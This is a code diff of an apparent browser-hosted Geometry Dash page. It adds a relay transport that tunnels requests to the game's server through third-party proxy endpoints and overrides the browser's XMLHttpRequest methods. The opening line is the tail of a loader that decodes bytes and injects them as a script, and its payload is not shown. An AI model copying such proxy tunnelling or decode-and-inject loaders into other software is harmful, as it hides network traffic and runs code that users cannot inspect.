TextDecoder().decode(o),s=document.createElement("script");s.textContent=c;var r=document.currentScript;if(r&&r.parentNode){r.parentNode.insertBefore(s,r.nextSibling)}else{(document.head||document.documentElement).appendChild(s)}}();</script>
+<script id="gd-vnet-relay-transport">
+(function(){
+'use strict';
+if (window.GDRelayWebSocket) return;
+var nativeFetch = window.fetch.bind(window);
+var RELAY_URL = 'https://gdserver.chedar.dev/vnet';
+var sessionCounter = 0;
+function destinationFromUrl(value) {
+  var parsed = new URL(String(value));
+  var parts = decodeURIComponent(parsed.pathname).split('/').filter(Boolean);
+  var target = parts.length ? parts[parts.length - 1] : '';
+  var match = /^([a-z0-9.-]+):(\\d+)$/i.exec(target);
+  if (!match) throw new Error('Unsupported gdserver TCP destination: ' + target);
+  var host = match[1].toLowerCase();
+  var port = Number(match[2]);
+  if (host !== 'www.boomlings.com' || port !== 443) {
+    throw new Error('gdserver relay only permits www.boomlings.com:443');
+  }
+  return { host: host, port: port };
+}
+function bytesOf(value) {
+  if (typeof value === 'string') return new TextEncoder().encode(value);
+  if (value instanceof ArrayBuffer) return new Uint8Array(value.slice(0));
+  if (ArrayBuffer.isView(value)) return new Uint8Array(value.buffer, value.byteOffset, value.byteLength).slice();
+  throw new TypeError('Unsupported TCP payload type');
+}
+function closeEvent(code, reason) {
+  var event;
+  try { event = new CloseEvent('close', { code: code || 1000, reason: reason || '', wasClean: !code || code === 1000 }); }
+  catch (_) { event = new Event('close'); }
+  return event;
+}
+class GDRelayWebSocket extends EventTarget {
+  constructor(url) {
+    super();
+    this.url = String(url);
+    this.protocols = [];
+    this.binaryType = 'arraybuffer';
+    this.CONNECTING = 0;
+    this.OPEN = 1;
+    this.CLOSING = 2;
+    this.CLOSED = 3;
+    this.readyState = this.CONNECTING;
+    this.onopen = null;
+    this.onmessage = null;
+    this.onerror = null;
+    this.onclose = null;
+    this._closed = false;
+    this._pumping = false;
+    this._queue = [];
+    this._bufferedAmount = 0;
+    this._controller = null;
+    this._wake = null;
+    this._wakeTimer = null;
+    this._idleDelay = 40;
+    try {
+      var destination = destinationFromUrl(this.url);
+      sessionCounter = (sessionCounter + 1) % 100000;
+      var suffix = String(sessionCounter).padStart(5, '0');
+      this._sessionId = String(Date.now()) + suffix;
+      this._host = destination.host;
+      this._port = destination.port;
+      this._destination = destination.host + '#raw.tcp.' + destination.port + '.' + this._sessionId;
+      Promise.resolve().then(() => {
+        if (this._closed) return;
+        this.readyState = this.OPEN;
+        this._emit('open', new Event('open'));
+      });
+    } catch (error) {
+      Promise.resolve().then(() => this._fail(error));
+    }
+  }
+  get bufferedAmount() { return this._bufferedAmount; }
+  get protocol() { return ''; }
+  get extensions() { return ''; }
+  _emit(type, event) {
+    var handler = this['on' + type];
+    if (typeof handler === 'function') {
+      try { handler.call(this, event); } catch (_) {}
+    }
+    try { this.dispatchEvent(event); } catch (_) {}
+  }
+  _enqueue(data) {
+    if (this._closed || this.readyState >= this.CLOSING) return;
+    if (data.byteLength > 4 * 1024 * 1024 || this._bufferedAmount + data.byteLength > 4 * 1024 * 1024) {
+      this._fail(new Error('gdserver relay send queue exceeded 4 MiB'));
+      return;
+    }
+    if (data.byteLength) {
+      this._queue.push(data);
+      this._bufferedAmount += data.byteLength;
+    }
+    if (this._wake) this._wake();
+    this._pump();
+  }
+  send(data) {
+    if (this.readyState === this.CONNECTING) throw new DOMException('WebSocket is still connecting', 'InvalidStateError');
+    if (this.readyState !== this.OPEN) return;
+    if (typeof Blob !== 'undefined' && data instanceof Blob) {
+      data.arrayBuffer().then(buffer => this._enqueue(new Uint8Array(buffer))).catch(error => this._fail(error));
+      return;
+    }
+    try { this._enqueue(bytesOf(data)); } catch (error) { this._fail(error); }
+  }
+  _take(maxBytes) {
+    if (!this._queue.length) return new Uint8Array(0);
+    var size = 0;
+    for (var i = 0; i < this._queue.length && size < maxBytes; i++) size += Math.min(this._queue[i].byteLength, maxBytes - size);
+    var output = new Uint8Array(size), offset = 0;
+    while (offset < size && this._queue.length) {
+      var chunk = this._queue[0], take = Math.min(chunk.byteLength, size - offset);
+      output.set(chunk.subarray(0, take), offset);
+      offset += take;
+      this._bufferedAmount -= take;
+      if (take === chunk.byteLength) this._queue.shift();
+      else this._queue[0] = chunk.subarray(take);
+    }
+    return output;
+  }
+  _wait(ms) {
+    return new Promise(resolve => {
+      var finished = false;
+      var finish = () => {
+        if (finished) return;
+        finished = true;
+        clearTimeout(this._wakeTimer);
+        this._wakeTimer = null;
+        this._wake = null;
+        resolve();
+      };
+      this._wake = finish;
+      this._wakeTimer = setTimeout(finish, ms);
+    });
+  }
+  async _pump() {
+    if (this._pumping || this._closed || this.readyState !== this.OPEN) return;
+    this._pumping = true;
+    try {
+      while (!this._closed && this.readyState === this.OPEN) {
+        var payload = this._take(1024 * 1024);
+        var controller = new AbortController();
+        this._controller = controller;
+        var response = await nativeFetch(RELAY_URL, {
+          method: 'POST',
+          mode: 'cors',
+          credentials: 'omit',
+          cache: 'no-store',
+          redirect: 'error',
+          headers: {
+            'Content-Type': 'application/octet-stream',
+            'X-Vnet-Host': this._destination,
+            'X-Vnet-Port': String(this._port)
+          },
+          body: payload,
+          signal: controller.signal
+        });
+        if (this._closed) return;
+        if (!response.ok) {
+          var detail = await response.text().catch(() => '');
+          throw new Error('gdserver /vnet returned HTTP ' + response.status + (detail ? ': ' + detail.slice(0, 240) : ''));
+        }
+        var incoming = new Uint8Array(await response.arrayBuffer());
+        if (this._closed) return;
+        if (incoming.byteLength) {
+          this._idleDelay = 40;
+          var data = incoming.buffer.slice(incoming.byteOffset, incoming.byteOffset + incoming.byteLength);
+          this._emit('message', new MessageEvent('message', { data: data }));
+        } else {
+          this._idleDelay = Math.min(250, this._idleDelay + 40);
+        }
+        this._controller = null;
+        if (!this._queue.length) await this._wait(this._idleDelay);
+      }
+    } catch (error) {
+      if (!this._closed) this._fail(error);
+    } finally {
+      this._controller = null;
+      this._pumping = false;
+      if (!this._closed && this.readyState === this.OPEN && this._queue.length) this._pump();
+    }
+  }
+  _fail(error) {
+    if (this._closed) return;
+    this._closed = true;
+    this.readyState = this.CLOSED;
+    if (this._controller) this._controller.abort();
+    if (this._wake) this._wake();
+    this._emit('error', new Event('error'));
+    this._emit('close', closeEvent(1011, String(error && error.message || error).slice(0, 120)));
+  }
+  close(code, reason) {
+    if (this._closed) return;
+    this.readyState = this.CLOSING;
+    this._closed = true;
+    if (this._controller) this._controller.abort();
+    if (this._wake) this._wake();
+    this.readyState = this.CLOSED;
+    this._emit('close', closeEvent(code || 1000, reason || ''));
+    // relay.py expires abandoned TCP sessions after 60 seconds of inactivity.
+  }
+}
+GDRelayWebSocket.CONNECTING = 0;
+GDRelayWebSocket.OPEN = 1;
+GDRelayWebSocket.CLOSING = 2;
+GDRelayWebSocket.CLOSED = 3;
+window.GDRelayWebSocket = GDRelayWebSocket;
+window.__gdVnetNativeFetch = nativeFetch;
+})();
+</script>
 <script id="gd-cyber-wisp-umd-loader" src="https://unpkg.com/@mercuryworkshop/libcurl-transport@2.0.6/dist/index.js"></script>
 <script id="gd-cyber-wisp-umd-v4">
 (function(){
@@ -146,6 +355,10 @@ var clientPromises=new Array(WISP_POOL.length).fill(null);
 var clientFailures=new Array(WISP_POOL.length).fill(0);
 var clientCooldownUntil=new Array(WISP_POOL.length).fill(0);
 var currentWispIndex=0;
+var relayClientPromise=null;
+var relayDisabled=false;
+var relayFailureReason=null;
+var RELAY_WS_URL='wss://gdserver.chedar.dev/ws/';
 function eligible(url){try{var h=new URL(url,document.baseURI).hostname.toLowerCase();return h==='boomlings.com'||h.endsWith('.boomlings.com')||h==='robtopgames.org'||h.endsWith('.robtopgames.org')||h==='ngfiles.com'||h.endsWith('.ngfiles.com')||h==='newgrounds.com'||h.endsWith('.newgrounds.com')||h==='geometrydashfiles.b-cdn.net'||h.endsWith('.geometrydashfiles.b-cdn.net')||h==='geometrydashfiles.com'||h.endsWith('.geometrydashfiles.com')||h==='audio.ngfiles.com'||h.endsWith('.audio.ngfiles.com')||h==='audio-download.ngfiles.com'||h.endsWith('.audio-download.ngfiles.com')||h==='api.geode-sdk.org'||h.endsWith('.api.geode-sdk.org');}catch(e){return false;}}
 function headersObject(h){var o={};if(!h)return o;try{if(h.forEach)h.forEach(function(v,k){o[String(k)]=String(v);});else for(var k in h)o[k]=h[k];}catch(e){}return o;}
 function headerObj(h){var o=headersObject(h);if(!o['User-Agent']&&!o['user-agent'])o['User-Agent']=' ';if(!o['Accept']&&!o['accept'])o['Accept']='*/*';return o;}
@@ -157,10 +370,12 @@ function wispDebug(){return /[?&]debug(?:=|&|$)/i.test(location.search);}
 function wispDiag(){if(!wispDebug())return false;try{console.info.apply(console,arguments);}catch(e){}return true;}
 function markBad(idx,ms,why){clientCooldownUntil[idx]=Date.now()+ms;clientFailures[idx]++;if(wispDebug())wispDiag('[gd-wisp] cooling down '+WISP_POOL[idx]+' for '+Math.round(ms/1000)+'s:',why);}
 function nextWispIndex(skipCurrent){var now=Date.now(),start=skipCurrent?((currentWispIndex+1)%WISP_POOL.length):currentWispIndex;for(var n=0;n<WISP_POOL.length;n++){var idx=(start+n)%WISP_POOL.length;if(clientCooldownUntil[idx]<=now)return idx;}return -1;}
+async function createRelayClient(){if(!window.LibcurlTransport||typeof window.LibcurlTransport.LibcurlClient!=='function')throw new Error('LibcurlTransport.LibcurlClient unavailable');if(typeof window.GDRelayWebSocket!=='function')throw new Error('gdserver VNET transport unavailable');var c=new window.LibcurlTransport.LibcurlClient({wisp:RELAY_WS_URL,websocket:RELAY_WS_URL,transport:window.GDRelayWebSocket});await timeout(c.init(),20000,'gdserver VNET initialization');if(!c.ready)throw new Error('gdserver VNET transport is not ready');window.__gdRelayClient=c;window.__gdRelayAvailable=true;wispDiag('[gd-relay] VNET transport ready:',RELAY_WS_URL);return c;}
+async function getRelayClient(){if(relayDisabled)throw new Error('gdserver relay disabled after a previous failure');if(!relayClientPromise){relayClientPromise=createRelayClient().catch(function(e){relayClientPromise=null;throw e;});}return relayClientPromise;}
 async function createClient(idx){var url=WISP_POOL[idx];var c=new window.LibcurlTransport.LibcurlClient({wisp:url,websocket:url,transport:'wisp'});await timeout(c.init(),20000,'libcurl/WISP initialization');if(!c.ready)throw new Error('libcurl/WISP transport is not ready');return c;}
 async function getClient(forceNext){if(!window.LibcurlTransport||typeof window.LibcurlTransport.LibcurlClient!=='function')throw new Error('LibcurlTransport.LibcurlClient unavailable');var idx=nextWispIndex(!!forceNext);if(idx<0){throw new Error('all WISP endpoints are temporarily cooling down');}currentWispIndex=idx;WISP=WISP_POOL[idx];window.__gdWispWispURL=WISP;window.__gdWispURL=WISP;var p=clientPromises[idx];if(!p){p=createClient(idx).then(function(c){window.__gdWispClient=c;window.__gdWispReady=true;wispDiag('[gd-wisp] libcurl/WISP ready:',WISP_POOL[idx]);return c;}).catch(function(e){clientPromises[idx]=null;window.__gdWispReady=false;markBad(idx,30000,e);throw e;});clientPromises[idx]=p;}var c=await p;wispDiag('[gd-wisp] using endpoint:',WISP_POOL[idx]);return {client:c,index:idx,url:WISP_POOL[idx]};}
-async function doFetch(input,init,target){init=init||{};var m=String(init.method||(input&&input.method)||'GET').toUpperCase(),u=new URL(target||((typeof input==='string')?input:input.url),document.baseURI),b=await bodyOf(input,init,m),h=headerObj(init.headers!=null?init.headers:(input&&input.headers)),signal=init.signal;var lastErr=null;for(var hop=0;hop<WISP_POOL.length;hop++){var info;try{info=await getClient(hop>0);}catch(e){lastErr=e;continue;}var c=info.client;var idx=info.index;try{var p=await timeout(c.session.fetch(u.href,{method:m,headers:h,body:b,redirect:'manual',signal:signal}),25000,'WISP request'),a=rawPairs(p),st=Number(p.status)||0;if(st===403||st===429||st===502||st===503||st===504){var wait=st===403?180000:90000;markBad(idx,wait,'upstream HTTP '+st);lastErr=new TypeError('WISP upstream refused '+st);continue;}if(st>=300&&st<400){var loc=null;a.forEach(function(q){if(String(q[0]).toLowerCase()==='location')loc=q[1];});if(loc){u=new URL(loc,u);if(st!==307&&st!==308){m='GET';b=undefined;delete h['Content-Type'];delete h['content-type'];}continue;}}return new Response(st===204||st===304||m==='HEAD'?null:p.body,{status:st,statusText:p.statusText||'',headers:respHeaders(p)});}catch(e){if(e&&e.name==='AbortError')throw e;markBad(idx,30000,e);lastErr=e;}}
-throw lastErr||new TypeError('all WISP endpoints failed');}
+async function relaySessionFetch(client,u,m,b,h,signal){var controller=new AbortController();var abortFromCaller=function(){controller.abort(signal&&signal.reason||new DOMException('The operation was aborted.','AbortError'));};if(signal){if(signal.aborted)abortFromCaller();else signal.addEventListener('abort',abortFromCaller,{once:true});}var timer=setTimeout(function(){controller.abort(new TypeError('gdserver VNET request timed out after 10000ms'));},10000);try{return await client.session.fetch(u.href,{method:m,headers:h,body:b,redirect:'manual',signal:controller.signal});}finally{clearTimeout(timer);if(signal)signal.removeEventListener('abort',abortFromCaller);}}
+async function doFetch(input,init,target){init=init||{};var m=String(init.method||(input&&input.method)||'GET').toUpperCase(),u=new URL(target||((typeof input==='string')?input:input.url),document.baseURI),b=await bodyOf(input,init,m),h=headerObj(init.headers!=null?init.headers:(input&&input.headers)),signal=init.signal;var relayEligible=u.hostname.toLowerCase()==='www.boomlings.com';if(!relayDisabled&&!relayEligible&&typeof window.__gdWispXhrProxyFallback==='function'){return window.__gdWispXhrProxyFallback(input,{method:m,headers:h,body:b,redirect:'manual',signal:signal},u.href);}if(relayEligible&&!relayDisabled){try{var relayClient=await getRelayClient();for(var redirects=0;redirects<6;redirects++){if(signal&&signal.aborted)throw signal.reason||new DOMException('The operation was aborted.','AbortError');var rp=await relaySessionFetch(relayClient,u,m,b,h,signal),ra=rawPairs(rp),rs=Number(rp.status)||0;if(rs===403||rs===408||rs===425||rs===429||rs===502||rs===503||rs===504)throw new TypeError('gdserver VNET upstream HTTP '+rs);if(rs>=300&&rs<400){var locationHeader=null;ra.forEach(function(q){if(String(q[0]).toLowerCase()==='location')locationHeader=q[1];});if(locationHeader){var redirected=new URL(locationHeader,u);if(redirected.hostname.toLowerCase()!=='www.boomlings.com'){u=redirected;throw new TypeError('gdserver redirect left the supported Boomlings host');}u=redirected;if(rs!==307&&rs!==308){m='GET';b=undefined;delete h['Content-Type'];delete h['content-type'];}continue;}}window.__gdRelayAvailable=true;window.__gdOnlineTransport='gdserver-vnet-primary';wispDiag('[gd-relay] Boomlings request completed through VNET:',rs,u.href);return new Response(rs===204||rs===304||m==='HEAD'?null:rp.body,{status:rs,statusText:rp.statusText||'',headers:respHeaders(rp)});}throw new TypeError('gdserver redirect limit exceeded');}catch(e){if(signal&&signal.aborted)throw e;relayDisabled=true;relayFailureReason=e;window.__gdRelayAvailable=false;window.__gdRelayDisabled=true;window.__gdOnlineTransport='wisp-fallback';wispDiag('[gd-relay] failed; switching to WISP fallback:',e);}}var lastErr=null;for(var hop=0;hop<WISP_POOL.length;hop++){var info;try{info=await getClient(hop>0);}catch(e){lastErr=e;continue;}var c=info.client;var idx=info.index;try{var p=await timeout(c.session.fetch(u.href,{method:m,headers:h,body:b,redirect:'manual',signal:signal}),25000,'WISP request'),a=rawPairs(p),st=Number(p.status)||0;if(st===403||st===408||st===425||st===429||st===502||st===503||st===504){var wait=st===403?180000:(st===429?90000:45000);markBad(idx,wait,'upstream HTTP '+st);lastErr=new TypeError('WISP upstream refused '+st);continue;}if(st>=300&&st<400){var loc=null;a.forEach(function(q){if(String(q[0]).toLowerCase()==='location')loc=q[1];});if(loc){u=new URL(loc,u);if(st!==307&&st!==308){m='GET';b=undefined;delete h['Content-Type'];delete h['content-type'];}continue;}}window.__gdOnlineTransport='wisp-fallback';return new Response(st===204||st===304||m==='HEAD'?null:p.body,{status:st,statusText:p.statusText||'',headers:respHeaders(p)});}catch(e){if(e&&e.name==='AbortError')throw e;markBad(idx,30000,e);lastErr=e;}}throw lastErr||new TypeError('all online transports failed');}
 var nativeOpen=XMLHttpRequest.prototype.open,nativeSend=XMLHttpRequest.prototype.send,nativeSet=XMLHttpRequest.prototype.setRequestHeader,nativeGet=XMLHttpRequest.prototype.getResponseHeader,nativeAll=XMLHttpRequest.prototype.getAllResponseHeaders,nativeAbort=XMLHttpRequest.prototype.abort;
 function ev(x,t){try{x.dispatchEvent(new Event(t));}catch(e){}}
 function def(o,n,g,set){try{Object.defineProperty(o,n,{configurable:true,enumerable:true,get:g,set:set});}catch(e){}}
@@ -183,7 +398,9 @@ XMLHttpRequest.prototype.getResponseHeader=function(n){var s=this.__gdWispXhrSta
 XMLHttpRequest.prototype.getAllResponseHeaders=function(){var s=this.__gdWispXhrState;if(!s)return nativeAll.apply(this,arguments);return s.rs<2?'':hall(s);};
 XMLHttpRequest.prototype.abort=function(){var s=this.__gdWispXhrState;if(!s)return nativeAbort.apply(this,arguments);s.ab=true;try{s.ctrl.abort();}catch(e){}s.rs=0;ev(this,'abort');ev(this,'loadend');};
 XMLHttpRequest.prototype.send=wsend;
-window.__gdOnlineTransport='cyberacademy-libcurl-wisp-pool-v1';
+window.__gdOnlineTransport='gdserver-vnet-primary-wisp-fallback-v1';
+window.__gdRelayAvailable=false;
+window.__gdRelayDisabled=false;
 })();
 </script><script>
 window.__gdScramjetOff=/[?&]noscramjet(=|&|$)/.test(location.search);
